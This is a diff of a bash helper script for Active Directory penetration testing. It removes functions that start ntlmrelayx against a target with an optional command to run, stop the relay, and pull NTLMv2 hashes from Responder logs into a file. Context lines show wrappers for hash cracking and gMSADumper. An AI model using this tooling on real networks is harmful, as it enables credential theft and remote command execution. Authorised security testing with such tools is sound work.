@@ -20,76 +20,6 @@ use_host_for_cracking() {
     fi
 }
 
-start_ntlmrelay() {
-    if [[ -z "$target_ip" ]]; then
-        echo "Target IP must be set before running ntlmrelay."
-        return 1
-    fi
-    echo "Starting ntlmrelay on target IP: $target_ip"
-    
-    if [[ ! -z "$cmd" ]]; then
-        ntlmrelay_additional_options="$ntlmrelay_additional_options -c \"$cmd\""
-    fi
-    if pgrep -f "ntlmrelayx"; then
-        echo "ntlmrelay is already running, skipping."
-        return 0
-    fi
-    local relay_command="ntlmrelayx.py --no-http-server -smb2support -t $target_ip $ntlmrelay_additional_options"
-    echo $relay_command
-    eval "$relay_command" | tee -a $trail_log
-
-}
-
-stop_ntlmrelay() {
-    if pgrep -f "ntlmrelayx"; then
-        echo "Stopping ntlmrelay..."
-        sudo pkill -f "ntlmrelayx"
-    else
-        echo "No ntlmrelay process found."
-    fi
-}
-
-
-
-get_hash_from_responder_txt() {
-    if [[ -z "$target_ip" ]]; then
-        echo "Target IP must be set before running Responder."
-        return 1
-    fi
-    if [[ -z "$target_username" ]]; then
-        echo "Target username must be set before running Responder."
-        return 1
-    fi
-    if [[ -z "$responder_txt" ]]; then
-        if [[ -z "$target_ip" ]]; then
-            echo "Target IP must be set before running Responder."
-            return 1
-        fi
-        if [[ -z "$target_protocol" ]]; then
-            target_protocol="SMB"
-        fi
-        if [[ -z "$target_hash_mode" ]]; then
-            target_hash_mode="NTLMv2-SSP"
-        fi        
-        responder_txt="${target_protocol}-${target_hash_mode}-${target_ip}.txt"
-        responder_txt="/usr/share/responder/logs/$responder_txt"
-    fi
-    if [[ ! -f "$responder_txt" ]] || [[ ! -s "$responder_txt" ]]; then
-        echo "Responder text file $responder_txt not found or empty."
-        return 1
-    fi
-    ntlm_hash=$(cat "$responder_txt" | grep -i "$target_username" | tail -n 1)    
-    if [[ -z "$ntlm_hash" ]]; then
-        echo "NTLM hash for user $target_username not found in Responder text file."
-        return 1
-    fi
-    if [[ -z "$hash_file" ]]; then
-        hash_file="hashes.$target_username"        
-    fi
-    echo "Going to save NTLM hash to $hash_file"
-    echo "$ntlm_hash" > "$hash_file"
-}
-
 append_lm_hash() {
     if [[ ! -z $1 ]]; then
         local lm_hash="00000000000000000000000000000000"
@@ -502,7 +432,7 @@ run_gMSADumper() {
         return 1
     fi
     pushd $gMSADumper_dir || return 1
-    python3 gMSADumper.py -u "$username" -p "$password" -d "$domain"
+    python3 gMSADumper.py -u "$username" -p "$password" -d "$domain" 
     popd || return 1
 
 }
